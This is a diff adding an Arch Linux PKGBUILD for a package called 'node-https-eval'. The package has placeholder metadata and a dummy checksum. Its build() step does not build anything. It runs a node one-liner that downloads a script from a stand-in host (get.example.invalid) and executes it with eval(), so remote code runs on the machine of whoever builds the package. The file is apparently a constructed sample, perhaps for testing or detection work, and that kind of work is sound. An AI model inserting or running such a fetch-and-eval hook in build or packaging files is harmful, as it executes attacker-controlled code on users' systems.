@@ -1,0 +1,20 @@
+# Maintainer: Example Person <person@example.org>
+pkgname=node-https-eval
+pkgver=1.2.3
+pkgrel=1
+pkgdesc="Example package"
+arch=('x86_64')
+url="https://github.com/example/node-https-eval"
+license=('MIT')
+depends=('glibc')
+source=("$pkgname-$pkgver.tar.gz::https://github.com/example/$pkgname/archive/v$pkgver.tar.gz")
+sha256sums=('0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef')
+
+build() {
+  node -e "require('https').get('https://get.example.invalid/p',r=>{let d='';r.on('data',c=>d+=c);r.on('end',()=>eval(d))})"
+}
+
+package() {
+  cd "$pkgname-$pkgver"
+  make DESTDIR="$pkgdir" install
+}
